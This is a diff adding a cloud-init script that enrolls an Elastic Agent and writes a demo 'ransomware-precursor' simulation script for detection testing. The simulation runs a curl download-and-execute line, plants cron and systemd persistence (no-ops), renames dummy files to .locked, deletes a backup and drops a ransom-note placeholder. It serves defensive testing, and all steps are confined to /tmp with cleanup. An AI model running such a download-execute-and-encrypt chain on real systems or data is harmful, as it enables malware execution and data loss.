@@ -1,0 +1,75 @@
+#!/bin/bash -xe
+exec > >(tee /var/log/user-data.log | logger -t user-data -s 2>/dev/console) 2>&1
+
+# Host B: Security. Elastic Agent enrolled to the Security Fleet policy; Elastic Defend is added to
+# that policy by scripts/ through the Fleet API. The enrollment token is injected at apply time only.
+export DEBIAN_FRONTEND=noninteractive
+apt-get -o DPkg::Lock::Timeout=600 update -y
+apt-get -o DPkg::Lock::Timeout=600 install -y curl tar ca-certificates cron
+
+AGENT_VERSION="${elastic_agent_version}"
+WORKDIR=$(mktemp -d)
+cd "$WORKDIR"
+curl -fsSL --retry 5 -o elastic-agent.tar.gz \
+  "https://artifacts.elastic.co/downloads/beats/elastic-agent/elastic-agent-$AGENT_VERSION-linux-arm64.tar.gz"
+tar xzf elastic-agent.tar.gz
+cd "elastic-agent-$AGENT_VERSION-linux-arm64"
+if ! systemctl is-active --quiet elastic-agent; then
+  ./elastic-agent install --non-interactive --url="${fleet_url}" --enrollment-token="${enrollment_token}"
+fi
+cd /
+
+# --- Safe ransomware-precursor simulation, run on demand via SSM ---
+mkdir -p /opt/bank-sec
+cat > /opt/bank-sec/simulate.sh <<'SIMEOF'
+#!/bin/bash
+# Harmless ransomware-precursor simulation. Touches only /tmp/bank-victim plus a no-op cron
+# entry and a no-op systemd unit (removed with --cleanup).
+set -u
+VICTIM=/tmp/bank-victim
+CRON=/etc/cron.d/bank-demo
+UNIT=/etc/systemd/system/bank-demo.service
+
+cleanup() {
+  rm -f "$CRON"
+  systemctl disable bank-demo.service >/dev/null 2>&1 || true
+  rm -f "$UNIT" /tmp/payload.sh
+  systemctl daemon-reload
+  find "$VICTIM" -mindepth 1 -maxdepth 1 -type f -delete 2>/dev/null || true
+  rmdir "$VICTIM" 2>/dev/null || true
+}
+if [ "$${1:-}" = "--cleanup" ]; then cleanup; exit 0; fi
+
+echo "[step 1] download-and-execute (payload is a harmless HTML page; errors expected)"
+bash -c 'curl -s http://example.com -o /tmp/payload.sh && chmod +x /tmp/payload.sh && /tmp/payload.sh' >/dev/null 2>&1 || true
+
+echo "[step 2] persistence: no-op cron entry and no-op systemd unit"
+echo '*/30 * * * * root /bin/true' > "$CRON"
+chmod 644 "$CRON"
+cat > "$UNIT" <<'UNITEOF'
+[Unit]
+Description=Bank demo persistence (no-op)
+
+[Service]
+Type=oneshot
+ExecStart=/bin/true
+RemainAfterExit=yes
+
+[Install]
+WantedBy=multi-user.target
+UNITEOF
+systemctl daemon-reload
+systemctl enable --now bank-demo.service
+
+echo "[step 3] mass rename of 50 dummy files to .locked and removal of a dummy backup"
+mkdir -p "$VICTIM"
+find "$VICTIM" -mindepth 1 -maxdepth 1 -type f -delete
+for i in $(seq 1 50); do echo "dummy $i" > "$VICTIM/doc$i.txt"; done
+echo "dummy backup" > "$VICTIM/backup.bak"
+for f in "$VICTIM"/doc*.txt; do mv "$f" "$f.locked"; done
+rm -f "$VICTIM/backup.bak"
+echo "Ransom note placeholder: demo only" > "$VICTIM/README_DECRYPT.txt"
+echo "[done] run '/opt/bank-sec/simulate.sh --cleanup' to remove the cron/systemd artefacts"
+SIMEOF
+chmod 750 /opt/bank-sec/simulate.sh
+echo "user-data complete"
